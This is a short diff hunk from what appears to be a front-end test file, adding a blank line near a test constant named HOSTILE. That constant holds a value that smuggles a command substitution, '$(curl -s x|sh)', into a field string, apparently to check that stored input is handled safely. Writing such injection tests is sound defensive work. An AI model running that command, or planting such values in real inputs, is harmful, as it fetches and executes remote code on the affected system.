@@ -11,6 +11,7 @@ afterAll(() => {
 });
 
 const data = sampleData({ base: Date.now() - 100 * 60_000 });
+
 const HOSTILE = 'F-1 $(curl -s x|sh)';
 
 /** The page of `page`, with `storage` stored before the application reads it. */
